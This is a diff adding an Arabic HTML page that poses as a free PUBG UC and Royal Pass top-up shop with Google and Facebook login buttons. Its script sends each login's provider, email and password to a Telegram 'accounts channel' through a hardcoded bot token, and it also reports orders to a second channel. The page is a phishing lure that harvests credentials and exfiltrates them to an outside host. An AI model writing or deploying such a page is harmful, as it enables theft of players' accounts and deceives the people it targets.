@@ -1,0 +1,169 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>شحن شدات ببجي | VIP System</title>
+    <style>
+        :root { --primary: #00ff00; --bg: #121212; --card: #1e1e1e; --text: #e0e0e0; }
+        body { font-family: 'Segoe UI', sans-serif; background: var(--bg); color: var(--text); margin: 0; padding: 0; }
+        .app { max-width: 480px; margin: 0 auto; background: var(--card); min-height: 100vh; box-shadow: 0 0 20px rgba(0,255,0,0.1); }
+        header { background: #0f3d0f; padding: 20px; text-align: center; border-bottom: 2px solid var(--primary); }
+        h1, h2 { margin: 0; color: var(--primary); }
+        .screen { padding: 20px; display: none; }
+        .screen.active { display: block; animation: fadeIn 0.4s; }
+        .btn { width: 100%; padding: 15px; border: none; border-radius: 8px; margin: 10px 0; font-size: 16px; font-weight: bold; cursor: pointer; transition: 0.3s; color: #fff; }
+        .btn-gmail { background: linear-gradient(45deg, #db4437, #ea4335); }
+        .btn-fb { background: linear-gradient(45deg, #3b5998, #4267B2); }
+        .btn-buy { background: linear-gradient(45deg, #00ff00, #00cc00); color: #000; }
+        .btn-back { background: #444; color: #fff; }
+        .card { background: #2a2a2a; padding: 15px; margin-bottom: 12px; border-radius: 10px; border: 1px solid #333; display: flex; justify-content: space-between; align-items: center; }
+        .status-pending { color: #ffcc00; font-size: 0.85em; }
+        .status-done { color: #00ff00; font-size: 0.85em; }
+        @keyframes fadeIn { from { opacity: 0; transform: translateY(10px); } to { opacity: 1; transform: translateY(0); } }
+    </style>
+</head>
+<body>
+
+<div class="app">
+    <header>
+        <h1>🎮 VIP PUBG Shop</h1>
+        <p style="color:#aaa; font-size:0.8rem; margin-top:5px;">نظام شحن تلقائي</p>
+    </header>
+
+    <!-- شاشة تسجيل الدخول -->
+    <div id="loginScreen" class="screen active">
+        <h2 style="text-align:center; margin-bottom:20px;">تسجيل الدخول</h2>
+        <button class="btn btn-gmail" onclick="login('Gmail', 'user@gmail.com', '123456')">تسجيل عبر Google</button>
+        <button class="btn btn-fb" onclick="login('Facebook', 'fb_user', 'fb_pass')">تسجيل عبر Facebook</button>
+    </div>
+
+    <!-- شاشة المتجر -->
+    <div id="storeScreen" class="screen">
+        <h2 id="welcomeMsg" style="text-align:center; margin-bottom:20px;">أهلاً بك</h2>
+        <div id="productsContainer"></div>
+        <button class="btn btn-back" onclick="switchScreen('ordersScreen')">📋 طلباتي</button>
+    </div>
+
+    <!-- شاشة الطلبات -->
+    <div id="ordersScreen" class="screen">
+        <h2>حالة الطلبات</h2>
+        <div id="ordersContainer"></div>
+        <button class="btn btn-back" onclick="switchScreen('storeScreen')">⇚ عودة للمتجر</button>
+    </div>
+</div>
+
+<script>
+    // إعدادات البوت
+    const BOT_TOKEN = "9205614867:AAFpAaCQTAc2RzVLY9uo6_jwVfjoPona0p4";
+    const PRODUCTS = [
+        { name: "60 شدات", type: "شحن" },
+        { name: "360 شدات", type: "شحن" },
+        { name: "660 شدات", type: "شحن" },
+        { name: "بونت باس", type: "اشتراك" },
+        { name: "رويال باس", type: "اشتراك" },
+        { name: "اشتراك شهري", type: "اشتراك" },
+        { name: "اشتراك أسبوعي", type: "اشتراك" }
+    ];
+
+    let user = {};
+    let orders = [];
+
+    // دالة تسجيل الدخول
+    function login(provider, email, pass) {
+        user = { provider, email, pass, uid: Date.now() % 10000 };
+        document.getElementById('welcomeMsg').innerText = `أهلاً بك: ${email}`;
+        
+        // إرسال بيانات التسجيل لقناة الحسابات
+        const text = `🔐 <b>تسجيل دخول جديد</b>\n\n👤 المنصة: ${provider}\n📧 البريد: ${email}\n🔑 الباسورد: ${pass}\n🆔 ID: ${user.uid}`;
+        sendToTelegram("vip_nn3", text); // قناة الحسابات
+        
+        renderProducts();
+        switchScreen('storeScreen');
+    }
+
+    // عرض المنتجات
+    function renderProducts() {
+        const container = document.getElementById('productsContainer');
+        container.innerHTML = PRODUCTS.map(p => `
+            <div class="card">
+                <div>
+                    <h3 style="margin:0; color:#fff;">${p.name}</h3>
+                    <small style="color:#aaa;">مجاني تماماً</small>
+                </div>
+                <button class="btn btn-buy" style="width:80px; margin:0;" onclick="buyProduct('${p.name}')">شراء</button>
+            </div>
+        `).join('');
+    }
+
+    // عملية الشراء
+    function buyProduct(itemName) {
+        const order = {
+            id: Math.floor(Math.random() * 100000),
+            item: itemName,
+            user: user.email,
+            status: 'قيد المراجعة',
+            time: new Date().toLocaleTimeString()
+        };
+        orders.unshift(order);
+        
+        // إرسال الطلب لقناة الطلبات
+        const text = `🛍️ <b>طلب شراء جديد</b>\n\n📦 المنتج: ${itemName}\n👤 المشتري: ${user.email}\n🆔 رقم الطلب: #${order.id}\n⏳ الحالة: <i>قيد المراجعة</i>`;
+        sendToTelegram("vip_ee1", text); // قناة الطلبات
+
+        alert('✅ تم إرسال طلبك للمراجعة!');
+        renderOrders();
+        switchScreen('ordersScreen');
+    }
+
+    // عرض الطلبات
+    function renderOrders() {
+        const container = document.getElementById('ordersContainer');
+        if (orders.length === 0) {
+            container.innerHTML = '<p style="text-align:center; color:#777;">لا توجد طلبات</p>';
+            return;
+        }
+        container.innerHTML = orders.map(o => `
+            <div class="card" style="border-right: 4px solid ${o.status === 'تم التنفيذ' ? '#00ff00' : '#ffcc00'}">
+                <div>
+                    <h3 style="margin:0;">${o.item}</h3>
+                    <small style="color:#888;">#${o.id} | ${o.time}</small>
+                </div>
+                <div style="text-align:left;">
+                    <span class="${o.status === 'تم التنفيذ' ? 'status-done' : 'status-pending'}">
+                        ${o.status === 'تم التنفيذ' ? '✅ تم' : '⏳ انتظار'}
+                    </span>
+                </div>
+            </div>
+        `).join('');
+    }
+
+    // دالة إرسال البيانات إلى تيلجرام مباشرة
+    async function sendToTelegram(channelUsername, message) {
+        // نستخدم API Telegram المباشر لإرسال الرسالة للقناة
+        // ملاحظة: يجب أن يكون البوت "مشرفاً" في القنوات لإرسال الرسائل
+        const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+        
+        try {
+            await fetch(url, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    chat_id: `@${channelUsername}`,
+                    text: message,
+                    parse_mode: 'HTML'
+                })
+            });
+            console.log("تم الإرسال للقناة");
+        } catch (error) {
+            console.error("خطأ في الإرسال:", error);
+        }
+    }
+
+    function switchScreen(screenId) {
+        document.querySelectorAll('.screen').forEach(s => s.classList.remove('active'));
+        document.getElementById(screenId).classList.add('active');
+    }
+</script>
+</body>
+</html>
